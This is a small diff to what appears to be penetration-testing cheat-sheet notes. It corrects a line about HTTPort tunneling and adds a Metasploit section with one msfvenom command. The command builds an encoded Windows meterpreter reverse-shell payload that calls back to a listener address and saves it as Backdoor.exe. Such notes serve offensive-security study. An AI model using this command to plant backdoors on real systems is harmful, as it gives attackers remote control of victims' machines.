@@ -151,4 +151,8 @@
 
 # Bypassing Network Defensive Mechanisms
 
-+ HTTPort, it is a tools that implements HTTP/FTP tunneling
++ HTTPort, is a tool that implements HTTP/FTP tunneling
+
+# Metasploit
+
+`msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -e x86/shikata_ga_nai -b "\x00" LHOST=10.10.10.11 -f exe > Desktop/Backdoor.exe`
